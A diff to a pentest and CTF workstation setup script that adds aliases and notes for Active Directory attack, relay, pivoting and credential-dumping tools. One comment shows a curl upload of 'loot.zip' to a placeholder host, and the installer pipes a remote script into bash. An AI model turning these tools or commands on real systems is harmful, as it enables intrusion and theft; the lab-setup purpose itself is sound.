+            atexec smbexec GetADUsers GetADComputers getTGT getST ticketer lookupsid \
+            reg rpcdump samrdump addcomputer dacledit owneredit rbcd findDelegation \
+            changepasswd ntlmrelayx mssqlclient; do
+    if command -v "impacket-$_imp" &>/dev/null; then
+        alias "$_imp=impacket-$_imp"
+    elif command -v "$_imp.py" &>/dev/null; then
+        alias "$_imp=$_imp.py"
+        alias "impacket-$_imp=$_imp.py"
+    fi
+done
+command -v impacket-smbclient &>/dev/null || { command -v smbclient.py &>/dev/null && alias impacket-smbclient='smbclient.py'; }
+unset _imp
 
 # ============================================
 # TOOL SHORTCUTS
 # ============================================
-alias responder='cd ~/tools/repos/Responder && python3 Responder.py'
-alias enum4linux-ng='~/tools/repos/enum4linux-ng/enum4linux-ng.py'
+alias responder='sudo python3 ~/tools/repos/Responder/Responder.py'
 alias gettgtpkinit='python3 ~/tools/repos/PKINITtools/gettgtpkinit.py'
 alias getnthash='python3 ~/tools/repos/PKINITtools/getnthash.py'
-alias penelope='~/tools/scripts/penelope.py'
+alias gets4uticket='python3 ~/tools/repos/PKINITtools/gets4uticket.py'
+alias gMSADumper='python3 ~/tools/repos/gMSADumper/gMSADumper.py'
 alias linpeas='~/tools/scripts/linpeas.sh'
 alias winpeas='~/tools/scripts/winpeas.exe'
 alias pspy='~/tools/scripts/pspy64'
-alias john='/usr/sbin/john'
+command -v john &>/dev/null || alias john='/usr/sbin/john'
 alias ferox='feroxbuster'
-alias rustscan='rustscan'
+alias ligolo='~/tools/ligolo-ng/proxy -selfcert'
+alias mitm6='sudo ~/.local/bin/mitm6'
+
+# BloodHound CE (Docker). First run prints the admin password — save it.
+bh-up() {
+    local cli=~/tools/bloodhound/bloodhound-cli
+    [[ -x "$cli" ]] || { echo "bloodhound-cli not found in ~/tools/bloodhound"; return 1; }
+    (cd ~/tools/bloodhound && if [[ -f ~/.config/bhce/docker-compose.yml ]]; then "$cli" up; else "$cli" install; fi)
+    echo "BloodHound CE: http://localhost:8080/ui/login (user: admin; lost password? bh-resetpwd)"
+}
+alias bh-down='(cd ~/tools/bloodhound && ./bloodhound-cli down)'
+alias bh-resetpwd='(cd ~/tools/bloodhound && ./bloodhound-cli resetpwd)'
+
+# Kerberos clock skew (KRB_AP_ERR_SKEW): sync this box's clock to the DC.
+# chrony is paused so it doesn't drag the clock back; `clockrestore` undoes it.
+# For a per-command fix without touching the system clock, use faketime:
+#   faketime '2026-01-01 12:00:00' getTGT.py ...
+clocksync() {
+    if [[ -z "$1" ]]; then
+        echo "Usage: clocksync <dc-ip>"
+        return 1
+    fi
+    sudo systemctl stop chrony 2>/dev/null
+    sudo ntpdate "$1" || sudo ntpdate -u "$1"
+}
+alias clockrestore='sudo systemctl start chrony && sudo chronyc makestep'
 
 # ============================================
 # HTB WORKFLOW
@@ -1787,9 +1799,6 @@ htb-list() {
 # ============================================
 # NETWORK & RECON
 # ============================================
-alias myip='ip -br -c a'
-alias ports='netstat -tulanp'
-alias listening='ss -tulpn'
 
 # Quick ping sweep
 sweep() {
@@ -1828,6 +1837,12 @@ dirscan() {
 serve() {
     local port="${1:-8000}"
     python3 -m http.server "$port"
+}
+
+# HTTP server that also accepts uploads (curl -F files=@loot.zip http://IP:8000/upload)
+upserve() {
+    local port="${1:-8000}"
+    uploadserver "$port"
 }
 
 # Quick SMB server
@@ -1891,8 +1906,8 @@ alias ~='cd ~'
 # NETWORK/RECON ALIASES
 # ============================================
 alias myip='ip -br -c addr show | grep UP'
-alias ports='netstat -tulanp'
-alias listening='ss -tulwn'
+alias ports='ss -tulanp'
+alias listening='ss -tulpn'
 alias vpncheck='ip addr show tun0 2>/dev/null || echo "No VPN connected"'
 alias htbip='ip addr show tun0 2>/dev/null | grep -oP "inet \K[\d.]+"'
 
@@ -1936,7 +1951,6 @@ alias gd='git diff'
 # ============================================
 alias python='python3'
 alias pip='pip3'
-alias serve='python3 -m http.server 8000'
 alias venv='python3 -m venv'
 
 # ============================================
@@ -2060,7 +2074,8 @@ gd                    # git diff
 ```bash
 python                # python3
 pip                   # pip3
-serve                 # python3 -m http.server 8000
+serve [port]          # python3 -m http.server (default 8000)
+upserve [port]        # HTTP server with upload endpoint
 venv                  # python3 -m venv
 ```
 
@@ -2209,7 +2224,7 @@ smbserver share . -smb2support
 - reg
 
 ### SMB
-- smbclient
+- impacket-smbclient (plain `smbclient` stays Samba's client)
 - smbserver
 
 ### Kerberos
@@ -2262,117 +2277,103 @@ cat > "$DOCS_DIR/TOOLS.txt" << 'EOFDOC'
 
 ## ACTIVE DIRECTORY
 
-- impacket - Full suite of AD attack tools
-- netexec (nxc) - Network service exploitation
-- bloodhound - Active Directory visualization
+- impacket (pipx) - secretsdump/GetUserSPNs/... (aliased without prefix)
+- netexec (nxc, pipx) - Network service exploitation (crackmapexec successor)
+- bloodhound-ce-python (pipx) - BloodHound CE collector from Linux
+- BloodHound CE - `bh-up` / `bh-down` (Docker, http://localhost:8080)
 - bloodyAD - AD privilege escalation framework
+- powerview (powerview.py) - PowerView over LDAP, from Linux
 - ldapdomaindump - LDAP enumeration
 - certipy-ad - Active Directory Certificate Services exploitation
 - sprayhound - Password spraying
 - kerbrute - Kerberos user enumeration
 - pypykatz - Pure-Python mimikatz (parses lsass/memory dumps offline)
-- coercer - Automates PetitPotam/DFSCoerce/PrinterBug-style coercion attacks
+- coercer - PetitPotam/DFSCoerce/PrinterBug-style coercion
 - donpapi - Domain-wide automated DPAPI secret harvesting
-- PKINITtools - Kerberos PKINIT + AD CS relaying, UnPAC-the-hash (~/tools/repos/PKINITtools)
+- mitm6 - IPv6 DNS takeover (alias runs it with sudo)
+- PKINITtools - gettgtpkinit / getnthash / gets4uticket (~/tools/repos/PKINITtools)
+- gMSADumper - gMSA password dumping
+- evil-winrm / evil-winrm-py - WinRM shells (the Python one handles Kerberos better)
+- krb5-user (kinit/klist), faketime, ntpdate - Kerberos + clock skew (`clocksync <dc-ip>`)
 
-## NETWORK TOOLS
+## NETWORK & PIVOTING
 
-- nmap - Network scanner
-- masscan - Fast port scanner
-- Responder - LLMNR/NBT-NS poisoner
-- chisel - Fast TCP/UDP tunnel
-- ligolo-ng - Advanced network pivoting
+- nmap, masscan, rustscan, naabu - Port scanning
+- Responder - LLMNR/NBT-NS poisoner (`responder`, runs with sudo)
+- chisel - TCP/UDP tunnel (linux binary in ~/tools/scripts, chisel.exe in ~/tools/windows)
+- ligolo-ng - TUN-based pivoting: `ligolo` (proxy), agents in ~/tools/ligolo-ng
+- xfreerdp - RDP client
 
 ## WEB APPLICATION
 
-- httpx - HTTP toolkit and probe
-- ffuf - Fast web fuzzer
-- gobuster - Directory/file brute-forcer
+- httpx, ffuf, gobuster, feroxbuster - Probing and content discovery
 - nuclei - Vulnerability scanner
-- nikto - Web server scanner
+- nikto, whatweb, wpscan - Server / CMS scanners
 - sqlmap - SQL injection exploitation
-- wfuzz - Web application fuzzer
-- whatweb - Web technology identifier
+- arjun - HTTP parameter discovery
+- git-dumper - Dump exposed .git directories
+- cewl - Custom wordlists from a site
+- katana - Web crawler
+- interactsh-client - OOB interaction detection (free Burp Collaborator)
+- playwright + Chromium - Headless browser for XSS-bot/SSRF challenges
 
 ## ENUMERATION
 
-- subfinder - Subdomain discovery
-- dnsx - DNS toolkit
-- enum4linux-ng - SMB/LDAP enumeration (~/tools/repos/enum4linux-ng)
-- enum4linux - Classic SMB enumeration
-- rustscan - Ultra-fast port scanner
-- naabu - Port scanner (ProjectDiscovery suite)
-- nbtscan - NetBIOS scanner
-- onesixtyone - SNMP scanner
-- smbmap - SMB share enumeration
-- netdiscover - Network discovery
-- katana - Web crawler (ProjectDiscovery)
-- gf - Pattern matching for bug hunting
-- anew - Append new lines (dedup tool)
+- subfinder, dnsx - Subdomain / DNS
+- enum4linux-ng (pipx), enum4linux - SMB/LDAP enumeration
+- nbtscan, onesixtyone, smbmap, netdiscover
+- gf, anew - Pattern matching / dedupe
 
-## WEB AUTOMATION
+## SHELLS & FILE TRANSFER
 
-- playwright + Chromium - Headless browser for XSS-bot/SSRF challenges
-- feroxbuster - Recursive web content discovery
-- interactsh-client - OOB interaction detection (free Burp Collaborator)
-
-## EXPLOITATION
-
+- penelope (pipx) - Auto-upgrading reverse shell handler
+- serve [port] - HTTP server; upserve [port] - HTTP server with /upload
+- smbserve [share] [path] - impacket SMB server
 - metasploit - Exploitation framework
-- evil-winrm - Windows Remote Management shell
-- penelope - Advanced reverse shell handler
-- ROPgadget - ROP chain builder
-- ropper - ROP chain finder
 
-## BINARY EXPLOITATION
+## BINARY EXPLOITATION & RE
 
-- pwntools - Python CTF/exploitation framework
-- pycryptodome - Cryptography library for crypto challenges
-- scapy - Packet crafting and analysis
-- gdb + pwndbg - Enhanced GDB for pwn challenges
-- gef - GDB Enhanced Features (downloaded to ~/.gdbinit-gef.py)
+- pwntools, ROPgadget, ropper, one_gadget
+- gdb + GEF (default), `pwndbg` (standalone command)
+- pycryptodome, gmpy2, z3-solver - Crypto challenges
+- scapy - Packet crafting
 
 ## FORENSICS & STEGANOGRAPHY
 
-- binwalk - Firmware/binary analysis
-- steghide - Steganography hide/extract
-- stegseek - Fast steghide bruteforcer
-- exiftool - Metadata extraction
-- foremost - File carving
+- binwalk, foremost, exiftool, pngcheck
+- steghide, stegseek, zsteg
+- volatility3 (vol) - Memory forensics
 
 ## POST-EXPLOITATION
 
-- linPEAS - Linux privilege escalation scanner
-- winPEAS - Windows privilege escalation scanner
+- linPEAS / winPEAS - Privilege escalation scanners
 - pspy64 - Linux process monitoring without root (~/tools/scripts/pspy64)
 
 ## WINDOWS BINARIES
 
 Located in ~/tools/windows/:
 
-- SharpHound.exe - BloodHound data collector
-- Seatbelt.exe - Windows host enumeration
-- Rubeus.exe - Kerberos abuse toolkit
+- SharpHound.exe - BloodHound CE collector
+- Seatbelt.exe, Rubeus.exe, SharpDPAPI.exe - GhostPack (SharpCollection builds)
 - PowerView.ps1 - Active Directory enumeration
 - Certify.exe - ADCS certificate exploitation (our Certify-2.0 fork)
-- KrbRelayUp.exe - Kerberos relay privilege escalation
-- PrintSpoofer64.exe - Printer spooler privilege escalation
-- GodPotato.exe - Token impersonation / potato attack
+- PrintSpoofer64.exe, GodPotato-NET4.exe - Token impersonation / potatoes
+- RunasCs.exe - Run processes as another user with known creds
 - mimikatz.exe - Credential extraction
-- chisel.exe - TCP/UDP tunnel (Windows client)
+- chisel.exe, ligolo-agent.exe - Pivoting agents
 - nc.exe - Netcat for Windows
 
 ## TOOL SHORTCUTS
 
-Some tools have quick-access shortcuts:
 ```bash
-responder              # ~/tools/repos/Responder/Responder.py
-enum4linux-ng          # ~/tools/repos/enum4linux-ng/enum4linux-ng.py
+responder              # sudo ~/tools/repos/Responder/Responder.py
 gettgtpkinit           # ~/tools/repos/PKINITtools/gettgtpkinit.py
 getnthash              # ~/tools/repos/PKINITtools/getnthash.py
-penelope               # ~/tools/scripts/penelope.py
-linpeas                # ~/tools/scripts/linpeas.sh
-winpeas                # ~/tools/scripts/winpeas.exe
+gMSADumper             # ~/tools/repos/gMSADumper/gMSADumper.py
+linpeas / winpeas      # ~/tools/scripts/
+ligolo                 # ~/tools/ligolo-ng/proxy -selfcert
+bh-up / bh-down        # BloodHound CE
+clocksync <dc-ip>      # fix Kerberos clock skew (clockrestore to undo)
 ```
 
 ## DIRECTORY LAYOUT
@@ -2380,26 +2381,18 @@ winpeas                # ~/tools/scripts/winpeas.exe
 ~/tools/
 ├── repos/              # Git repositories
 │   ├── Responder/
-│   ├── enum4linux-ng/
 │   ├── PEASS-ng/
-│   ├── penelope/
 │   ├── PKINITtools/
-│   ├── pwndbg/
-│   ├── SecLists/
+│   ├── gMSADumper/
+│   ├── SecLists -> /usr/share/seclists (or a clone)
 │   └── PayloadsAllTheThings/
-├── scripts/            # Quick access scripts
-│   ├── linpeas.sh
-│   ├── winpeas.exe
-│   └── penelope.py
+├── scripts/            # Target-side binaries (linpeas, pspy64, chisel)
+├── ligolo-ng/          # proxy + agent / agent.exe
+├── bloodhound/         # bloodhound-cli
 └── windows/            # Windows binaries
-    ├── SharpHound.exe
-    ├── Seatbelt.exe
-    ├── Rubeus.exe
-    └── PowerView.ps1
 
-~/wordlists/            # Password and fuzzing lists
-└── SecLists/           # Full SecLists collection
-    └── rockyou.txt     # Symlinked for easy access
+~/wordlists/            # Quick-access symlinks + rockyou.txt
+└── SecLists/
 ```
 
 ---
@@ -3014,10 +3007,41 @@ for pkg in "${KDE_PACKAGES[@]}"; do
     fi
 done
 
-if [[ ${#KDE_FOUND[@]} -gt 0 ]]; then
+# Safety net (Parrot 7 ships KDE Plasma + SDDM by default): never pull KDE/SDDM
+# out from under the box unless a working MATE session and LightDM greeter are
+# installed first — otherwise the next boot has no login screen.
+mate_session_ready() {
+    [[ -f /usr/share/xsessions/mate.desktop ]] && command_exists mate-session && command_exists lightdm
+}
+if [[ ${#KDE_FOUND[@]} -gt 0 ]] && ! mate_session_ready; then
+    log_info "KDE detected — installing MATE + LightDM before removing it..."
+    apt-get install "${APT_OPTS[@]}" mate-desktop-environment-core lightdm 2>&1 | tee -a "$LOG_FILE" || true
+    package_installed slick-greeter || package_installed lightdm-gtk-greeter \
+        || apt_install_if_available lightdm-gtk-greeter || true
+fi
+
+if [[ ${#KDE_FOUND[@]} -gt 0 ]] && ! mate_session_ready; then
+    log_error "MATE session or LightDM still missing — NOT removing KDE (would leave no usable login screen)."
+    log_warn "Install mate-desktop-environment-core + lightdm manually, then re-run to finish the switch."
+elif [[ ${#KDE_FOUND[@]} -gt 0 ]]; then
+    # Hand the display-manager role to LightDM before SDDM goes away
+    echo "/usr/sbin/lightdm" > /etc/X11/default-display-manager
+    DEBIAN_FRONTEND=noninteractive dpkg-reconfigure lightdm 2>&1 | tee -a "$LOG_FILE" || true
+    systemctl enable lightdm 2>&1 | tee -a "$LOG_FILE" || true
+    if systemctl list-unit-files display-manager.service &>/dev/null; then
+        ln -sf /lib/systemd/system/lightdm.service /etc/systemd/system/display-manager.service
+    fi
+
     log_warn "KDE/Plasma packages found, removing: ${KDE_FOUND[*]}"
     DEBIAN_FRONTEND=noninteractive apt-get purge -y "${KDE_FOUND[@]}" 2>&1 | tee -a "$LOG_FILE" || true
     log_info "KDE/Plasma removed"
+
+    # Post-check: if the greeter got removed as collateral, put it back
+    if ! command_exists lightdm; then
+        log_warn "LightDM vanished during KDE removal — reinstalling"
+        apt-get install "${APT_OPTS[@]}" lightdm lightdm-gtk-greeter 2>&1 | tee -a "$LOG_FILE" || true
+        systemctl enable lightdm 2>/dev/null || true
+    fi
 else
     log_skip "No KDE/Plasma packages found"
 fi
@@ -3147,18 +3171,16 @@ fi
 # ============================================
 log_section "Phase 16: Installing Claude Code CLI"
 
-if command_exists claude; then
-    log_skip "Claude Code already installed: $(claude --version 2>/dev/null | head -1)"
+# Native installer (Anthropic's recommended method; auto-updates itself).
+# Installs per-user to ~/.local/bin/claude — run it as the target user.
+if as_user "command -v claude" &>/dev/null || [[ -x "$USER_HOME/.local/bin/claude" ]]; then
+    log_skip "Claude Code already installed: $(as_user 'claude --version' 2>/dev/null | head -1)"
 else
-    log_info "Installing Claude Code..."
-    if command_exists npm; then
-        if npm install -g @anthropic-ai/claude-code 2>&1 | tee -a "$LOG_FILE"; then
-            log_success "Claude Code installed: $(claude --version 2>/dev/null | head -1)"
-        else
-            log_warn "Claude Code npm install failed — try: npm install -g @anthropic-ai/claude-code"
-        fi
+    log_info "Installing Claude Code (native installer)..."
+    if as_user "curl -fsSL https://claude.ai/install.sh | bash" 2>&1 | tee -a "$LOG_FILE"; then
+        log_success "Claude Code installed: $(as_user '~/.local/bin/claude --version' 2>/dev/null | head -1)"
     else
-        log_warn "npm not available — skipping Claude Code install (run: npm install -g @anthropic-ai/claude-code)"
+        log_warn "Claude Code install failed — run as $USERNAME: curl -fsSL https://claude.ai/install.sh | bash"
     fi
 fi
 
@@ -3224,7 +3246,7 @@ echo -e "${NC}\n"
 echo -e "${YELLOW}Account:${NC} ${GREEN}$USERNAME${NC} | ${YELLOW}Password:${NC} ${GREEN}$USERNAME${NC}"
 echo ""
 echo -e "${CYAN}✓ Installed:${NC}"
-echo -e "  • Go 1.23.3 + security tools"
+echo -e "  • Go $(/usr/local/go/bin/go env GOVERSION 2>/dev/null) + security tools"
 echo -e "  • Bash shell with HTB Pwnbox color scheme"
 echo -e "  • John the Ripper + Hashcat"
 [[ "$IS_VIRTUALBOX" == "true" ]] && echo -e "  • VirtualBox Guest Additions"
